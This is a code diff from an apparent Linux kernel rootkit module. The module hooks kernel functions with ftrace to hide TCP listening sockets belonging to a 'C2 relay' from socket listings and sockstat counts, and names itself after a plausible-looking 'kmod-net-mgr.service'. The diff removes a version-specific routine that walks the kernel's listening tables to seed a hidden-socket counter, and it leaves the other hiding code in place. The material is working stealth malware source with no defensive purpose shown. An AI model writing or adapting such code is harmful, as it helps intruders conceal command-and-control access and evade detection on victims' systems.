@@ -1948,74 +1948,9 @@ static struct ftrace_hook hooks[] = {
 };
 #endif
 
-/* Pre-existing hidden listeners (the C2 relay binds before the module is
- * loaded) flow through no hash hook after load, so their rows stay hidden
- * by the seq filter while sockstat keeps counting them. Walk the listening
- * table ONCE here, in sleepable process context, and seed the counter. The
- * 3.10 hang came from this walk running in the sockstat read path under the
- * socket-table lock, not from the walk itself. */
-static notrace int nch_seed_hidden_listeners(void)
-{
-    struct inet_hashinfo *h = (struct inet_hashinfo *)resolve_sym("tcp_hashinfo");
-    int seeded = 0;
-    if (!h)
-        return 0;
-    rcu_read_lock();
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,10,0)
-    /* 6.1+ has lhash2 only; 5.10/5.15 carry both tables for every listener,
-     * and the listen bucket there is a union whose nulls_head is the same
-     * memory as head. */
-    if (h->lhash2) {
-        unsigned int i;
-        for (i = 0; i <= h->lhash2_mask; i++) {
-            struct sock *sk;
-            struct hlist_nulls_node *node;
-            sk_nulls_for_each_rcu(sk, node, &h->lhash2[i].nulls_head) {
-                if (sk->sk_state == TCP_LISTEN && should_hide_sock(sk)) {
-                    nch_hidden_tcp_sock_acquire(sk);
-                    seeded++;
-                }
-            }
-        }
-    }
-#elif LINUX_VERSION_CODE >= KERNEL_VERSION(5,0,0)
-    {
-        /* 5.0/5.4: listening_hash bucket head is a plain hlist_head and
-         * every listener is inserted there (lhash2 is a parallel table). */
-        int i;
-        for (i = 0; i < INET_LHTABLE_SIZE; i++) {
-            struct sock *sk;
-            sk_for_each_rcu(sk, &h->listening_hash[i].head) {
-                if (sk->sk_state == TCP_LISTEN && should_hide_sock(sk)) {
-                    nch_hidden_tcp_sock_acquire(sk);
-                    seeded++;
-                }
-            }
-        }
-    }
-#else
-    {
-        /* 3.10..4.x: listening_hash bucket head is an hlist_nulls_head. */
-        int i;
-        for (i = 0; i < INET_LHTABLE_SIZE; i++) {
-            struct sock *sk;
-            struct hlist_nulls_node *node;
-            sk_nulls_for_each_rcu(sk, node, &h->listening_hash[i].head) {
-                if (sk->sk_state == TCP_LISTEN && should_hide_sock(sk)) {
-                    nch_hidden_tcp_sock_acquire(sk);
-                    seeded++;
-                }
-            }
-        }
-    }
-#endif
-    rcu_read_unlock();
-    return seeded;
-}
 notrace int hiding_tcp_init(void)
 {
     init_cached_ip();
-    (void)nch_seed_hidden_listeners();
     (void)nch_dbus_svc();  /* SMP: pre-decode "kmod-net-mgr.service" at init */
     
     /* Optional: symbol coverage differs per kernel (6.1 lacks
